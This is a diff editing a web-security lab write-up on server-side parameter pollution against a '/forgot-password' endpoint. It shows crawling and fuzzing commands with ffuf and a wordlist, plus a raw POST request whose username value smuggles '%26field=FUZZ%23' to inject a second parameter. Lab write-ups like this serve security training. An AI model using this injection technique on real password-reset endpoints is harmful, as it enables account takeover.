@@ -78,17 +78,17 @@ To solve the lab, log in as the `administrator` and delete `carlos`.
         ```sh
         echo "https://uuid.web-security-academy.net/" | hakrawler | sort -u
         ```
-    2. Notice an interesting endpoint `/forgot-password`, which otherwise could be found by exploring the application.
-    3. Try SSPP the data of the POST request of `/forgot-password` endpoint. Quick way to URL encode characters.
+       Notice an interesting endpoint `/forgot-password`, which otherwise could be found by exploring the application.
+    2. Try SSPPoluting the data of the POST request of `/forgot-password` endpoint. Quick way to URL encode characters.
         ```sh
         echo -n "<insert character>" | jq -sRr @uri
         ```
-    5. **`x4`** to export a raw_request to a designated file, to FUZZ.
-    6. Using **[Server-side variable names](https://github.com/antichown/burp-payloads/blob/master/Server-side%20variable%20names.pay)** payload, find out the value for `field`.
+    3. Export (**`x4`**) a raw_request to a designated file.
+    4. FUZZ using **[Server-side variable names](https://github.com/antichown/burp-payloads/blob/master/Server-side%20variable%20names.pay)** payload, to find out the value of `field`.
         ```sh
         ffuf -request request.txt -w serversidevariablenames.txt -u https://uuid.web-security-academy.net/forgot-password -c
         ```
-        Raw request
+        request.txt
         ```
         POST https://uuid.web-security-academy.net/forgot-password HTTP/2.0
         user-agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:130.0) Gecko/20100101 Firefox/130.0
@@ -107,8 +107,6 @@ To solve the lab, log in as the `administrator` and delete `carlos`.
         te: trailers
 
         csrf=YCtubTgoFPyal8fAO0kXNuKC90RZvtTi&username=administrator%26field=FUZZ%23
-                                                                               ^
-                                                                               |
         ```
 
 > NOTE:<br>
